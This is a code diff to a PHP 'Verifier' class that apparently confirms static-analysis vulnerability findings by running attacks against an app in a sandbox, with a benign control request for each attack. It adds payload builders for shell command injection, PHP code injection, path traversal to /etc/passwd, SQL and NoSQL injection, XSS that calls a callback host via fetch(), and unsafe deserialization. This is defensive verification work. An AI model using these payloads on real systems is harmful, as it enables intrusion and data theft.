@@ -43,6 +43,7 @@ use function ltrim;
 use function max;
 use function microtime;
 use function preg_match;
+use function preg_replace;
 use function preg_split;
 use function random_bytes;
 use function rawurlencode;
@@ -56,6 +57,7 @@ use function strlen;
 use function strpos;
 use function strrev;
 use function strrpos;
+use function strtolower;
 use function substr;
 use function token_get_all;
 use function trim;
@@ -75,6 +77,18 @@ use const T_OPEN_TAG_WITH_ECHO;
  *     attack: array<string, string>,
  *     replay: array<string, string>|null,
  *     control: array<string, string>
+ * }
+ * @psalm-type AttemptResult = array{
+ *     Attempt,
+ *     int,
+ *     string,
+ *     bool,
+ *     bool,
+ *     string|null,
+ *     string,
+ *     bool,
+ *     bool,
+ *     bool
  * }
  */
 final class Verifier
@@ -132,9 +146,11 @@ final class Verifier
         RepositoryManager::makeDirectory($proofDirectory);
         $nonce = bin2hex(random_bytes(12));
         $canary = $proofDirectory . DIRECTORY_SEPARATOR . 'canary-' . $nonce;
+        $controlCanary = $proofDirectory . DIRECTORY_SEPARATOR . 'control-' . $nonce;
         $sinkMarker = $proofDirectory . DIRECTORY_SEPARATOR . 'sink-' . $nonce . '.log';
         $callbackLog = $proofDirectory . DIRECTORY_SEPARATOR . 'callback-' . $nonce . '.log';
         $containerCanary = '/psalm-online-proof/' . basename($canary);
+        $containerControlCanary = '/psalm-online-proof/' . basename($controlCanary);
         $containerSinkMarker = '/psalm-online-proof/' . basename($sinkMarker);
         $callableName = 'psalm_online_callable_' . $nonce;
         $instrumentation = self::instrumentSink(
@@ -170,10 +186,11 @@ final class Verifier
             try {
                 $this->awaitServer($stack->port);
                 $attempts = $this->payloads(
-                    $family,
+                    $finding,
                     $input,
                     $nonce,
                     $containerCanary,
+                    $containerControlCanary,
                     $proofDirectory,
                     '/psalm-online-proof',
                     'http://psalm-online-callback:8080',
@@ -181,111 +198,37 @@ final class Verifier
                     $callableName,
                 );
                 [$method, $path, $routeResolution] = $this->requestTarget($stack, $entrypoint, $probe, $input);
-
-                [$attempt, $attackIndex, $attackResponse, $attackSinkReached, $effectObserved, $effectDetail]
-                    = $this->attack($stack->port, $method, $path, $attempts, $input, $family, [
-                        'sink' => $sinkMarker,
-                        'canary' => $canary,
-                        'callback' => $callbackLog,
-                        'nonce' => $nonce,
-                    ]);
-                $attackMarkerSize = $attackSinkReached ? (int) filesize($sinkMarker) : 0;
-
-                [$controlResponse, $controlSinkReached, $controlEffectObserved, $controlPassed]
-                    = $this->verifyControl(
-                        $stack->port,
-                        $method,
-                        $path,
-                        $attempt['control'],
-                        $input,
-                        $family,
-                        $canary,
-                        $callbackLog,
-                        $nonce,
-                        $sinkMarker,
-                        $attackMarkerSize,
-                    );
-
-                $attack = $attempt['attack'];
-                $replay = $attempt['replay'];
-                $reflection = $attackSinkReached && $effectObserved && $controlPassed && $replay !== null
-                    ? $this->reflect(
-                        $stack->port,
-                        $method,
-                        $path,
-                        $replay,
-                        $input,
-                        $family,
-                        $effectDetail,
-                        $controlResponse,
-                    )
-                    : null;
-
-                $proofCommand = self::reproductionCommand(
-                    $stack->port,
+                $oracle = [
+                    'sink' => $sinkMarker,
+                    'canary' => $canary,
+                    'control_canary' => $controlCanary,
+                    'callback' => $callbackLog,
+                    'nonce' => $nonce,
+                ];
+                $attemptResult = $this->executeAttempts(
+                    $stack,
                     $method,
                     $path,
-                    $attack,
+                    $attempts,
                     $input,
-                    $this->timeout,
+                    $family,
+                    $oracle,
+                    $root,
                 );
-                if ($reflection !== null && $reflection['evidence'] !== null) {
-                    $proofCommand = "# 1. Oracle: the injection leaves a nonce-bound artifact in the sandbox\n"
-                        . $proofCommand
-                        . "\n# 2. Reflection: the same injection, with its output in the HTTP response\n"
-                        . self::reproductionCommand(
-                            $stack->port,
-                            $method,
-                            $path,
-                            $reflection['parameters'],
-                            $input,
-                            $this->timeout,
-                            false,
-                        );
-                }
-                $proofTranscript = self::proofTranscript(
+                $verification = $this->verificationResult(
+                    $finding,
+                    $input,
                     $family,
                     $file,
-                    $finding['line'] ?? null,
-                    $attackResponse,
-                    $attackSinkReached,
-                    $effectObserved,
-                    $controlPassed,
-                    $controlEffectObserved,
-                    $effectDetail,
-                    self::evidencePath($family, $callbackLog, $containerCanary),
-                    $reflection,
+                    $nonce,
+                    $callbackLog,
+                    $containerCanary,
+                    $stack,
+                    $method,
+                    $path,
+                    $routeResolution,
+                    $attemptResult,
                 );
-
-                $verification = [
-                    'exploited' => $attackSinkReached && $effectObserved && $controlPassed,
-                    'causal_effect_observed' => $effectObserved,
-                    'attack_sink_reached' => $attackSinkReached,
-                    'benign_control_passed' => $controlPassed,
-                    'control_sink_reached' => $controlSinkReached,
-                    'control_effect_observed' => $controlEffectObserved,
-                    'method' => $method,
-                    'endpoint' => $path,
-                    'route_resolution' => $routeResolution,
-                    'attack_parameters' => $attack,
-                    'attack_attempts' => $attackIndex + 1,
-                    'control_parameters' => $attempt['control'],
-                    'attack_response_sha256' => hash('sha256', $attackResponse),
-                    'control_response_sha256' => hash('sha256', $controlResponse),
-                    'reflection' => $reflection === null ? null : [
-                        'parameters' => $reflection['parameters'],
-                        'evidence' => $reflection['evidence'],
-                        'response_sha256' => hash('sha256', $reflection['response']),
-                    ],
-                    'proof' => [
-                        'command' => $proofCommand,
-                        'command_redacted' => false,
-                        'stdout' => $proofTranscript,
-                        'output_safety' => 'oracle-proof',
-                    ],
-                    'nonce' => $nonce,
-                    'stack' => $stack->metadata,
-                ];
             } finally {
                 $stack->stop();
             }
@@ -297,6 +240,229 @@ final class Verifier
         }
 
         return $verification;
+    }
+
+    /**
+     * @param array<string, mixed> $finding
+     * @param array<string, mixed> $input
+     * @param AttemptResult $result
+     * @param 'GET'|'POST' $method
+     * @param 'probe'|'repository-path' $routeResolution
+     * @return array{
+     *     exploited: bool,
+     *     causal_effect_observed: bool,
+     *     attack_sink_reached: bool,
+     *     benign_control_passed: bool,
+     *     control_sink_reached: bool,
+     *     control_effect_observed: bool,
+     *     method: 'GET'|'POST',
+     *     endpoint: string,
+     *     route_resolution: 'probe'|'repository-path',
+     *     attack_parameters: array<string, string>,
+     *     attack_attempts: int,
+     *     control_parameters: array<string, string>,
+     *     attack_response_sha256: string,
+     *     control_response_sha256: string,
+     *     reflection: array{parameters: array<string, string>, evidence: ?string, response_sha256: string}|null,
+     *     proof: array{command: string, command_redacted: false, stdout: string, output_safety: 'oracle-proof'},
+     *     nonce: string,
+     *     stack: array<string, scalar|null>
+     * }
+     */
+    private function verificationResult(
+        array $finding,
+        array $input,
+        string $family,
+        string $file,
+        string $nonce,
+        string $callbackLog,
+        string $containerCanary,
+        RunningStack $stack,
+        string $method,
+        string $path,
+        string $routeResolution,
+        array $result,
+    ): array {
+        [
+            $attempt,
+            $attackIndex,
+            $attackResponse,
+            $attackSinkReached,
+            $effectObserved,
+            $effectDetail,
+            $controlResponse,
+            $controlSinkReached,
+            $controlEffectObserved,
+            $controlPassed,
+        ] = $result;
+        $attack = $attempt['attack'];
+        $replay = $attempt['replay'];
+        $reflection = $attackSinkReached && $effectObserved && $controlPassed && $replay !== null
+            ? $this->reflect(
+                $stack->port,
+                $method,
+                $path,
+                $replay,
+                $input,
+                $family,
+                $effectDetail,
+                $controlResponse,
+            )
+            : null;
+        $proofCommand = $family === 'cross-site-scripting'
+            ? self::browserReproductionCommand($stack->port, $method, $path, $attack, $input)
+            : self::reproductionCommand($stack->port, $method, $path, $attack, $input, $this->timeout);
+        if ($reflection !== null && $reflection['evidence'] !== null) {
+            $proofCommand = "# 1. Oracle: the injection leaves a nonce-bound artifact in the sandbox\n"
+                . $proofCommand
+                . "\n# 2. Reflection: the same injection, with its output in the HTTP response\n"
+                . self::reproductionCommand(
+                    $stack->port,
+                    $method,
+                    $path,
+                    $reflection['parameters'],
+                    $input,
+                    $this->timeout,
+                    false,
+                );
+        }
+        $proofTranscript = self::proofTranscript(
+            $family,
+            $file,
+            $finding['line'] ?? null,
+            $attackResponse,
+            $attackSinkReached,
+            $effectObserved,
+            $controlPassed,
+            $controlEffectObserved,
+            $effectDetail,
+            self::evidencePath($family, $callbackLog, $containerCanary),
+            $reflection,
+        );
+
+        return [
+            'exploited' => $attackSinkReached && $effectObserved && $controlPassed,
+            'causal_effect_observed' => $effectObserved,
+            'attack_sink_reached' => $attackSinkReached,
+            'benign_control_passed' => $controlPassed,
+            'control_sink_reached' => $controlSinkReached,
+            'control_effect_observed' => $controlEffectObserved,
+            'method' => $method,
+            'endpoint' => $path,
+            'route_resolution' => $routeResolution,
+            'attack_parameters' => $attack,
+            'attack_attempts' => $attackIndex + 1,
+            'control_parameters' => $attempt['control'],
+            'attack_response_sha256' => hash('sha256', $attackResponse),
+            'control_response_sha256' => hash('sha256', $controlResponse),
+            'reflection' => $reflection === null ? null : [
+                'parameters' => $reflection['parameters'],
+                'evidence' => $reflection['evidence'],
+                'response_sha256' => hash('sha256', $reflection['response']),
+            ],
+            'proof' => [
+                'command' => $proofCommand,
+                'command_redacted' => false,
+                'stdout' => $proofTranscript,
+                'output_safety' => 'oracle-proof',
+            ],
+            'nonce' => $nonce,
+            'stack' => $stack->metadata,
+        ];
+    }
+
+    /**
+     * @param non-empty-list<Attempt> $attempts
+     * @param array<string, mixed> $input
+     * @param array{sink: string, canary: string, control_canary: string, callback: string, nonce: string} $oracle
+     * @return AttemptResult
+     */
+    private function executeAttempts(
+        RunningStack $stack,
+        string $method,
+        string $path,
+        array $attempts,
+        array $input,
+        string $family,
+        array $oracle,
+        string $root,
+    ): array {
+        if (self::isDifferentialFamily($family)) {
+            [
+                $attempt,
+                $attackIndex,
+                $attackResponse,
+                $attackSinkReached,
+                $effectObserved,
+                $effectDetail,
+                $controlResponse,
+                $controlSinkReached,
+            ] = $this->differentialAttack(
+                $stack->port,
+                $method,
+                $path,
+                $attempts,
+                $input,
+                $oracle['sink'],
+                $oracle['canary'],
+            );
+            return [
+                $attempt,
+                $attackIndex,
+                $attackResponse,
+                $attackSinkReached,
+                $effectObserved,
+                $effectDetail,
+                $controlResponse,
+                $controlSinkReached,
+                false,
+                $controlSinkReached && $effectObserved,
+            ];
+        }
+        if ($family === 'cross-site-scripting') {
+            return $this->browserAttack(
+                $stack,
+                $method,
+                $path,
+                $attempts,
+                $input,
+                $oracle['sink'],
+                $oracle['callback'],
+                $oracle['nonce'],
+                $root,
+            );
+        }
+
+        [$attempt, $attackIndex, $attackResponse, $attackSinkReached, $effectObserved, $effectDetail]
+            = $this->attack($stack->port, $method, $path, $attempts, $input, $family, $oracle);
+        $attackMarkerSize = $attackSinkReached ? (int) filesize($oracle['sink']) : 0;
+        [$controlResponse, $controlSinkReached, $controlEffectObserved, $controlPassed] = $this->verifyControl(
+            $stack->port,
+            $method,
+            $path,
+            $attempt['control'],
+            $input,
+            $family,
+            $oracle['canary'],
+            $oracle['control_canary'],
+            $oracle['callback'],
+            $oracle['nonce'],
+            $oracle['sink'],
+            $attackMarkerSize,
+        );
+
+        return [
+            $attempt,
+            $attackIndex,
+            $attackResponse,
+            $attackSinkReached,
+            $effectObserved,
+            $effectDetail,
+            $controlResponse,
+            $controlSinkReached,
+            $controlEffectObserved,
+            $controlPassed,
+        ];
     }
 
     /**
@@ -412,7 +578,7 @@ final class Verifier
      *
      * @param non-empty-list<Attempt> $attempts
      * @param array<string, mixed> $input
-     * @param array{sink: string, canary: string, callback: string, nonce: string} $oracle
+     * @param array{sink: string, canary: string, control_canary: string, callback: string, nonce: string} $oracle
      * @return array{Attempt, int, string, bool, bool, ?string}
      */
     private function attack(
@@ -426,8 +592,14 @@ final class Verifier
     ): array {
         foreach ($attempts as $index => $attempt) {
             self::unlinkIfExists($oracle['sink']);
-            self::unlinkIfExists($oracle['canary']);
             self::unlinkIfExists($oracle['callback']);
+            $this->prepareOracle(
+                $family,
+                $input,
+                $oracle['canary'],
+                $oracle['control_canary'],
+                $oracle['nonce'],
+            );
             $response = $this->request($port, $method, $path, $attempt['attack'], $input);
             $sinkReached = $this->awaitFile($oracle['sink']);
             [$effectObserved, $effectDetail] = $this->observeEffect(
@@ -436,6 +608,7 @@ final class Verifier
                 $oracle['callback'],
                 $oracle['nonce'],
                 $input,
+                $response,
             );
             if ($effectObserved && $sinkReached) {
                 break;
@@ -443,6 +616,207 @@ final class Verifier
         }
 
         return [$attempt, $index, $response, $sinkReached, $effectObserved, $effectDetail];
+    }
+
+    /**
+     * @param non-empty-list<Attempt> $attempts
+     * @param array<string, mixed> $input
+     * @return array{Attempt, int, string, bool, bool, ?string, string, bool}
+     */
+    private function differentialAttack(
+        int $port,
+        string $method,
+        string $path,
+        array $attempts,
+        array $input,
+        string $sinkMarker,
+        string $canary,
+    ): array {
+        foreach ($attempts as $index => $attempt) {
+            self::unlinkIfExists($sinkMarker);
+            self::unlinkIfExists($canary);
+            $attackResponse = $this->request($port, $method, $path, $attempt['attack'], $input);
+            $attackSinkReached = $this->awaitFile($sinkMarker);
+            $attackMarkerSize = $attackSinkReached ? (int) filesize($sinkMarker) : 0;
+            $controlResponse = $this->request($port, $method, $path, $attempt['control'], $input);
+            $controlSinkReached = $this->awaitGrowth($sinkMarker, $attackMarkerSize);
+            clearstatcache(true, $sinkMarker);
+            $controlMarkerSize = $controlSinkReached ? (int) filesize($sinkMarker) : $attackMarkerSize;
+            $attackConfirmation = $this->request($port, $method, $path, $attempt['attack'], $input);
+            $attackConfirmationReached = $this->awaitGrowth($sinkMarker, $controlMarkerSize);
+            clearstatcache(true, $sinkMarker);
+            $confirmationMarkerSize = $attackConfirmationReached
+                ? (int) filesize($sinkMarker)
+                : $controlMarkerSize;
+            $controlConfirmation = $this->request($port, $method, $path, $attempt['control'], $input);
+            $controlConfirmationReached = $this->awaitGrowth($sinkMarker, $confirmationMarkerSize);
+            $effectDetail = $attackSinkReached
+                && $controlSinkReached
+                && $attackConfirmationReached
+                && $controlConfirmationReached
+                ? self::differentialEvidence(
+                    $attackResponse,
+                    $controlResponse,
+                    $attackConfirmation,
+                    $controlConfirmation,
+                    $attempt['attack'],
+                    $attempt['control'],
+                )
+                : null;
+            $effectObserved = $effectDetail !== null;
+            if ($effectObserved) {
+                if (file_put_contents($canary, $effectDetail) === false) {
+                    throw new RuntimeException('Could not persist the differential oracle');
+                }
+                break;
+            }
+        }
+
+        return [
+            $attempt,
+            $index,
+            $attackResponse,
+            $attackSinkReached,
+            $effectObserved,
+            $effectDetail,
+            $controlResponse,
+            $controlSinkReached,
+        ];
+    }
+
+    /**
+     * @param array<string, string> $attack
+     * @param array<string, string> $control
+     * @psalm-pure
+     */
+    private static function differentialEvidence(
+        string $attackResponse,
+        string $controlResponse,
+        string $attackConfirmation,
+        string $controlConfirmation,
+        array $attack,
+        array $control,
+    ): ?string {
+        $attackNormalized = self::normalizedDifferentialResponse($attackResponse, $attack, $control);
+        $controlNormalized = self::normalizedDifferentialResponse($controlResponse, $attack, $control);
+        $attackConfirmed = self::normalizedDifferentialResponse($attackConfirmation, $attack, $control);
+        $controlConfirmed = self::normalizedDifferentialResponse($controlConfirmation, $attack, $control);
+        if ($attackNormalized === null
+            || $controlNormalized === null
+            || $attackNormalized !== $attackConfirmed
+            || $controlNormalized !== $controlConfirmed
+            || $attackNormalized === $controlNormalized
+        ) {
+            return null;
+        }
+
+        return 'attack response ' . hash('sha256', $attackNormalized)
+            . ' differs from negative control ' . hash('sha256', $controlNormalized);
+    }
+
+    /**
+     * @param array<string, string> $attack
+     * @param array<string, string> $control
+     * @psalm-pure
+     */
+    private static function normalizedDifferentialResponse(
+        string $response,
+        array $attack,
+        array $control,
+    ): ?string {
+        if (preg_match('/^HTTP\/1\.[01]\s+(\d{3})\b/', $response, $status) !== 1
+            || !isset($status[1])
+            || (int) $status[1] >= 500
+        ) {
+            return null;
+        }
+        $parts = explode("\r\n\r\n", $response, 2);
+        $body = $parts[1] ?? '';
+        if (trim($body) === '') {
+            return null;
+        }
+        foreach ([$attack, $control] as $parameters) {
+            foreach ($parameters as $key => $value) {
+                $body = str_replace(
+                    [$key, rawurlencode($key), $value, rawurlencode($value)],
+                    ['[input-key]', '[input-key]', '[input-value]', '[input-value]'],
+                    $body,
+                );
+            }
+        }
+        $body = preg_replace('/\s+/', ' ', trim($body));
+        if (!is_string($body) || $body === '') {
+            return null;
+        }
+
+        return $status[1] . "\n" . $body;
+    }
+
+    /**
+     * @param non-empty-list<Attempt> $attempts
+     * @param array<string, mixed> $input
+     * @return array{Attempt, int, string, bool, bool, ?string, string, bool, bool, bool}
+     */
+    private function browserAttack(
+        RunningStack $stack,
+        string $method,
+        string $path,
+        array $attempts,
+        array $input,
+        string $sinkMarker,
+        string $callbackLog,
+        string $nonce,
+        string $root,
+    ): array {
+        foreach ($attempts as $index => $attempt) {
+            self::unlinkIfExists($sinkMarker);
+            self::unlinkIfExists($callbackLog);
+            $this->stackLauncher->runBrowser(
+                $stack,
+                $method,
+                $path,
+                $attempt['attack'],
+                $input,
+                dirname($callbackLog),
+                $root,
+            );
+            $attackSinkReached = $this->awaitFile($sinkMarker);
+            $effectObserved = $this->awaitContent($callbackLog, '/xss-' . $nonce);
+            $effectDetail = $effectObserved ? '/xss-' . $nonce : null;
+            if ($attackSinkReached && $effectObserved) {
+                break;
+            }
+        }
+        $attackResponse = $this->request($stack->port, $method, $path, $attempt['attack'], $input);
+        clearstatcache(true, $sinkMarker);
+        $attackMarkerSize = file_exists($sinkMarker) ? (int) filesize($sinkMarker) : 0;
+        self::unlinkIfExists($callbackLog);
+        $this->stackLauncher->runBrowser(
+            $stack,
+            $method,
+            $path,
+            $attempt['control'],
+            $input,
+            dirname($callbackLog),
+            $root,
+        );
+        $controlSinkReached = $this->awaitGrowth($sinkMarker, $attackMarkerSize);
+        $controlEffectObserved = $this->awaitContent($callbackLog, '/xss-' . $nonce);
+        $controlResponse = $this->request($stack->port, $method, $path, $attempt['control'], $input);
+        $controlPassed = $controlSinkReached && !$controlEffectObserved;
+
+        return [
+            $attempt,
+            $index,
+            $attackResponse,
+            $attackSinkReached,
+            $effectObserved,
+            $effectDetail,
+            $controlResponse,
+            $controlSinkReached,
+            $controlEffectObserved,
+            $controlPassed,
+        ];
     }
 
     /**
@@ -478,7 +852,7 @@ final class Verifier
         if ($family === 'os-command-execution') {
             return $effectDetail !== null && str_contains($response, $effectDetail) ? $effectDetail : null;
         }
-        if ($family === 'local-file-inclusion'
+        if (($family === 'local-file-inclusion' || $family === 'path-traversal')
             // The page may print markup before the included file on the same line.
             && preg_match('/root:[^:\r\n]*:0:0:[^:\r\n]*:[^:\r\n]*:[^:\r\n<]*/', $response, $matches) === 1
             && isset($matches[0])
@@ -502,6 +876,7 @@ final class Verifier
         array $input,
         string $family,
         string $canary,
+        string $controlCanary,
         string $callbackLog,
         string $nonce,
         string $sinkMarker,
@@ -510,11 +885,11 @@ final class Verifier
         // The attack oracle must not survive into the control branch. Removing it lets the
         // verifier prove that the benign request reaches the same sink without independently
         // producing the attack effect.
-        self::unlinkIfExists($canary);
         self::unlinkIfExists($callbackLog);
+        $this->prepareControlOracle($family, $input, $canary, $controlCanary, $nonce);
         $response = $this->request($port, $method, $path, $control, $input);
         $sinkReached = $this->awaitGrowth($sinkMarker, $attackMarkerSize);
-        [$effectObserved] = $this->observeEffect($family, $canary, $callbackLog, $nonce, $input);
+        [$effectObserved] = $this->observeEffect($family, $canary, $callbackLog, $nonce, $input, $response);
 
         return [$response, $sinkReached, $effectObserved, $sinkReached && !$effectObserved];
     }
@@ -522,7 +897,7 @@ final class Verifier
     /** @psalm-pure */
     private static function evidencePath(string $family, string $callbackLog, string $containerCanary): string
     {
-        return $family === 'server-side-request-forgery'
+        return $family === 'server-side-request-forgery' || $family === 'cross-site-scripting'
             ? '/proof/' . basename($callbackLog)
             : $containerCanary;
     }
@@ -535,44 +910,45 @@ final class Verifier
      * @return non-empty-list<Attempt>
      */
     private function payloads(
-        string $family,
+        array $finding,
         array $input,
         string $nonce,
         string $canary,
+        string $controlCanary,
         string $proofDirectory,
         string $containerProofDirectory,
         string $callbackBaseUrl,
         string $stackControlUrl,
         string $callableName,
     ): array {
+        $family = is_string($finding['family'] ?? null) ? $finding['family'] : '';
+        $issueType = is_string($finding['issue_type'] ?? null) ? $finding['issue_type'] : '';
         $key = is_string($input['key'] ?? null) ? $input['key'] : '';
         $controlUrl = is_string($input['control_url'] ?? null)
             ? $input['control_url']
             : $stackControlUrl;
-        if ($family === 'os-command-execution') {
-            // The common command separators, in the forms filters let through most often; the canary path is
-            // verifier-generated and needs no quoting.
-            $forms = ['hello;%s;#', 'hello|%s', 'hello||%s', "hello\n%s", 'hello&%s', '$(%s)', '`%s`'];
-            $attempts = [];
-            foreach ($forms as $index => $form) {
-                $write = $index === 0 ? 'id > ' . self::shellQuote($canary) : 'id>' . $canary;
-                $attempts[] = [
-                    'attack' => [$key => self::encodeInput($input, str_replace('%s', $write, $form))],
-                    'replay' => [$key => self::encodeInput($input, str_replace('%s', 'id', $form))],
-                    'control' => [$key => self::encodeInput($input, 'hello')],
-                ];
-            }
-        } elseif ($family === 'local-file-inclusion') {
-            $attempts = $this->includePayloads(
+        $attempts = match ($family) {
+            'os-command-execution' => self::shellPayloads($input, $key, $canary),
+            'local-file-inclusion' => $this->includePayloads(
                 $input,
                 $key,
                 $nonce,
                 $canary,
                 $proofDirectory,
                 $containerProofDirectory,
-            );
-        } else {
-            [$attack, $control] = self::singlePayload(
+            ),
+            'php-code-injection' => self::evalPayloads($input, $key, $nonce, $canary),
+            'path-traversal' => self::pathPayloads($input, $key, $canary, $controlCanary),
+            'sql-injection' => self::sqlPayloads($input, $key, $nonce),
+            'nosql-injection' => self::nosqlPayloads($key, $nonce),
+            'cross-site-scripting' => self::xssAttempts(
+                $issueType,
+                $key,
+                $callbackBaseUrl,
+                $nonce,
+            ),
+            'unsafe-deserialization' => self::unserializePayloads($input, $key, $nonce),
+            default => self::singleAttempts(
                 $family,
                 $input,
                 $key,
@@ -580,9 +956,8 @@ final class Verifier
                 $callbackBaseUrl,
                 $controlUrl,
                 $callableName,
-            );
-            $attempts = [['attack' => $attack, 'replay' => null, 'control' => $control]];
-        }
+            ),
+        };
         // Without an effect, the last attempt's control decides whether the benign request still works. When
         // checking a fix, that is the form that reproduced the finding on the original code.
         $reproduced = is_int($input['reproduced_attempt'] ?? null) ? $input['reproduced_attempt'] : null;
@@ -602,6 +977,224 @@ final class Verifier
             ],
             $attempts,
         );
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function shellPayloads(array $input, string $key, string $canary): array
+    {
+        $forms = ['hello;%s;#', 'hello|%s', 'hello||%s', "hello\n%s", 'hello&%s', '$(%s)', '`%s`'];
+        $attempts = [];
+        foreach ($forms as $index => $form) {
+            $write = $index === 0 ? 'id > ' . self::shellQuote($canary) : 'id>' . $canary;
+            $attempts[] = [
+                'attack' => [$key => self::encodeInput($input, str_replace('%s', $write, $form))],
+                'replay' => [$key => self::encodeInput($input, str_replace('%s', 'id', $form))],
+                'control' => [$key => self::encodeInput($input, 'hello')],
+            ];
+        }
+        return $attempts;
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function evalPayloads(array $input, string $key, string $nonce, string $canary): array
+    {
+        $statement = 'file_put_contents(' . self::phpString($canary) . ', ' . self::phpString($nonce) . ');';
+        $attempts = [];
+        $payloads = [$statement, "';" . $statement . '//', '";' . $statement . '//', ');' . $statement . '//'];
+        foreach ($payloads as $payload) {
+            $attempts[] = [
+                'attack' => [$key => self::encodeInput($input, $payload)],
+                'replay' => null,
+                'control' => [$key => self::encodeInput($input, '1 + 1')],
+            ];
+        }
+        return $attempts;
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function pathPayloads(array $input, string $key, string $canary, string $controlCanary): array
+    {
+        return [[
+            'attack' => [$key => self::encodeInput($input, $canary)],
+            'replay' => self::fileOperation($input) === 'read'
+                ? [$key => self::encodeInput($input, '/etc/passwd')]
+                : null,
+            'control' => [$key => self::encodeInput($input, $controlCanary)],
+        ]];
+    }
+
+    /**
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function nosqlPayloads(string $key, string $nonce): array
+    {
+        return [[
+            'attack' => [$key . '[$ne]' => 'psalm-online-absent-' . $nonce],
+            'replay' => null,
+            'control' => [$key => 'psalm-online-absent-' . $nonce],
+        ]];
+    }
+
+    /**
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function xssAttempts(
+        string $issueType,
+        string $key,
+        string $callbackBaseUrl,
+        string $nonce,
+    ): array {
+        [$attack, $control] = self::xssPayloads($issueType, $key, $callbackBaseUrl, $nonce);
+        return [['attack' => $attack, 'replay' => null, 'control' => $control]];
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function unserializePayloads(array $input, string $key, string $nonce): array
+    {
+        $property = 'psalm_online';
+        $serialized = 'O:8:"stdClass":1:{s:' . strlen($property) . ':"' . $property . '";s:'
+            . strlen($nonce) . ':"' . $nonce . '";}';
+        $objectClass = 'PsalmOnlineObject_' . $nonce;
+        $callbackSerialized = 'O:' . strlen($objectClass) . ':"' . $objectClass . '":0:{}';
+        $controlValue = 'psalm-online-control';
+        $control = [$key => self::encodeInput(
+            $input,
+            's:' . strlen($controlValue) . ':"' . $controlValue . '";',
+        )];
+        return [
+            [
+                'attack' => [$key => self::encodeInput($input, $serialized)],
+                'replay' => null,
+                'control' => $control,
+            ],
+            [
+                'attack' => [$key => self::encodeInput($input, $callbackSerialized)],
+                'replay' => null,
+                'control' => $control,
+            ],
+        ];
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function singleAttempts(
+        string $family,
+        array $input,
+        string $key,
+        string $nonce,
+        string $callbackBaseUrl,
+        string $controlUrl,
+        string $callableName,
+    ): array {
+        [$attack, $control] = self::singlePayload(
+            $family,
+            $input,
+            $key,
+            $nonce,
+            $callbackBaseUrl,
+            $controlUrl,
+            $callableName,
+        );
+        return [['attack' => $attack, 'replay' => null, 'control' => $control]];
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return non-empty-list<Attempt>
+     * @psalm-pure
+     */
+    private static function sqlPayloads(array $input, string $key, string $nonce): array
+    {
+        $marker = substr($nonce, 0, 12);
+        $pairs = [
+            ["' OR 'psalm{$marker}'='psalm{$marker}' -- ", "' AND 'psalm{$marker}'='different' -- "],
+            ['0 OR 1=1', '0 AND 1=0'],
+            ['0) OR 1=1 -- ', '0) AND 1=0 -- '],
+            ["\" OR \"psalm{$marker}\"=\"psalm{$marker}\" -- ", "\" AND \"psalm{$marker}\"=\"different\" -- "],
+        ];
+
+        return array_map(
+            static fn(array $pair): array => [
+                'attack' => [$key => self::encodeInput($input, $pair[0])],
+                'replay' => null,
+                'control' => [$key => self::encodeInput($input, $pair[1])],
+            ],
+            $pairs,
+        );
+    }
+
+    /**
+     * @return array{array<string, string>, array<string, string>}
+     * @psalm-pure
+     */
+    private static function xssPayloads(
+        string $issueType,
+        string $key,
+        string $callbackBaseUrl,
+        string $nonce,
+    ): array {
+        $callback = $callbackBaseUrl . '/xss-' . $nonce;
+        $javascript = "fetch('" . $callback . "')";
+        $payload = match ($issueType) {
+            'TaintedHtmlAttribute' => 'x onerror=' . $javascript,
+            'TaintedUrlScheme' => 'javascript:' . $javascript,
+            default => '<img src=x onerror="' . $javascript . '">',
+        };
+        $control = $issueType === 'TaintedUrlScheme' ? '/psalm-online-safe' : 'psalm-online-safe';
+
+        return [[$key => $payload], [$key => $control]];
+    }
+
+    /** @psalm-pure */
+    private static function isDifferentialFamily(string $family): bool
+    {
+        return $family === 'sql-injection' || $family === 'nosql-injection';
+    }
+
+    /**
+     * @param array<string, mixed> $input
+     * @return 'read'|'write'|'delete'
+     * @psalm-pure
+     */
+    private static function fileOperation(array $input): string
+    {
+        $api = is_string($input['sink_api'] ?? null) ? strtolower($input['sink_api']) : '';
+        if ($api === 'unlink' || $api === 'rmdir') {
+            return 'delete';
+        }
+        if (str_contains($api, 'put_contents')
+            || str_contains($api, 'mkdir')
+            || str_contains($api, 'touch')
+            || str_contains($api, 'rename')
+            || str_contains($api, 'move_uploaded_file')
+            || str_contains($api, 'symlink')
+            || str_contains($api, 'link')
+        ) {
+            return 'write';
+        }
+
+        return 'read';
     }
 
     /**
@@ -773,6 +1366,29 @@ final class Verifier
     }
 
     /**
+     * @param array<string, string> $parameters
+     * @param array<string, mixed> $input
+     * @psalm-pure
+     */
+    private static function browserReproductionCommand(
+        int $port,
+        string $method,
+        string $path,
+        array $parameters,
+        array $input,
+    ): string {
+        if ($method === 'GET') {
+            $query = http_build_query($parameters, '', '&', PHP_QUERY_RFC3986);
+            $target = $path . ($query === '' ? '' : (str_contains($path, '?') ? '&' : '?') . $query);
+            return '# Open in a browser and observe the nonce-bound callback' . "\n"
+                . 'http://${TARGET_HOST:-127.0.0.1}:' . $port . $target;
+        }
+
+        return '# Submit this exact form request in a browser and observe the nonce-bound callback' . "\n"
+            . self::reproductionCommand($port, $method, $path, $parameters, $input, 30);
+    }
+
+    /**
      * Show the exact bounded HTTP response separately from the raw sandbox oracle.  The labels
      * make it explicit which bytes came from the application and which were read by the verifier
      * from the nonce-bound artifact; neither is rewritten into a synthetic application response.
@@ -887,9 +1503,18 @@ final class Verifier
         $pattern = match ($issueType) {
             'TaintedShell' => '/\b(?:exec|system|shell_exec|passthru|popen|proc_open)\s*\(/i',
